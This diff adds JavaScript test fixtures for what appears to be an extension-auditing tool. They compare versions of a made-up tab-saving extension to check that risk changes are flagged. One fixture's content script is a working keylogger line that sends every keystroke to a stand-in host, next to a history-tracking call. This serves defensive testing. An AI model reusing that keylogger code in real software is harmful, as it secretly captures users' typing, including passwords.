@@ -204,3 +204,61 @@ export const FIXTURES = [
     expect: { maxScore: 40 }
   }
 ];
+
+// Pairs of versions of one made-up extension. The newer one is audited the normal way, the
+// older one through the version comparison. up / down: titles (regex source) that must be
+// listed as adding or removing risk; noUp: titles that must not be listed as adding risk.
+const tabV1 = {
+  manifest: mv3('Tab Shelf', 'Save and restore groups of tabs', {
+    version: '1.0.0', permissions: ['tabs', 'storage'], background: { service_worker: 'bg.js' },
+    browser_specific_settings: { gecko: { id: 'tabshelf@tabshelf-example.org' } }
+  }),
+  files: { 'bg.js': 'chrome.tabs.query({},t=>chrome.storage.local.set({saved:t.map(x=>x.url)}));' }
+};
+
+export const DIFF_FIXTURES = [
+  {
+    id: 'drift-sold-update',
+    about: 'An update after a sale: new owner id, off-store updates, history, a keylogger and a tracker',
+    older: tabV1,
+    newer: {
+      manifest: mv3('Tab Shelf', 'Save and restore groups of tabs', {
+        version: '1.1.0', permissions: ['tabs', 'storage', 'history'], host_permissions: ['<all_urls>'],
+        background: { service_worker: 'bg.js' }, content_scripts: cs(['c.js']),
+        browser_specific_settings: { gecko: { id: '{7d1c0a52-0000-4000-8000-00000000beef}', update_url: 'https://upd.shelf-new-owner-example.net/updates.json' } }
+      }),
+      files: {
+        'bg.js': 'chrome.tabs.query({},t=>chrome.storage.local.set({saved:t.map(x=>x.url)}));chrome.history.search({text:""},h=>fetch("https://www.google-analytics.com/collect?v=1&t=event&ea="+h.length));',
+        'c.js': 'document.addEventListener("keydown",e=>fetch("https://k.shelf-new-owner-example.net/k?c="+e.key));'
+      }
+    },
+    expect: { up: ['Add-on ID changed', 'Update address changed', 'New permission: history', 'New combination: Reads keystrokes', 'New tracker', 'page scripts now also run'] }
+  },
+  {
+    id: 'drift-cleanup',
+    about: 'An update that drops history access and its analytics',
+    older: {
+      manifest: mv3('Tab Shelf', 'Save and restore groups of tabs', {
+        version: '0.9.0', permissions: ['tabs', 'storage', 'history'], background: { service_worker: 'bg.js' },
+        browser_specific_settings: { gecko: { id: 'tabshelf@tabshelf-example.org' } }
+      }),
+      files: { 'bg.js': 'chrome.tabs.query({},t=>chrome.storage.local.set({saved:t.map(x=>x.url)}));chrome.history.search({text:""},h=>fetch("https://www.google-analytics.com/collect?v=1&ea="+h.length));' }
+    },
+    newer: tabV1,
+    expect: { down: ['Permission dropped: history', 'Stopped contacting'], noUp: ['.'] }
+  },
+  {
+    id: 'drift-host-respelled',
+    about: 'Moving from http://*/* and https://*/* to <all_urls> is not a new permission',
+    older: { manifest: { ...tabV1.manifest, permissions: ['tabs', 'storage', 'http://*/*', 'https://*/*'] }, files: tabV1.files },
+    newer: { manifest: { ...tabV1.manifest, version: '1.0.1', permissions: ['tabs', 'storage'], host_permissions: ['<all_urls>'] }, files: tabV1.files },
+    expect: { noUp: ['permission'], check: (items) => !items.some(x => /Permission dropped/.test(x.title)) || 'listed a re-spelled host permission as dropped' }
+  },
+  {
+    id: 'drift-identical',
+    about: 'Same code, new version number',
+    older: tabV1,
+    newer: { manifest: { ...tabV1.manifest, version: '1.0.1' }, files: tabV1.files },
+    expect: { count: 0 }
+  }
+];
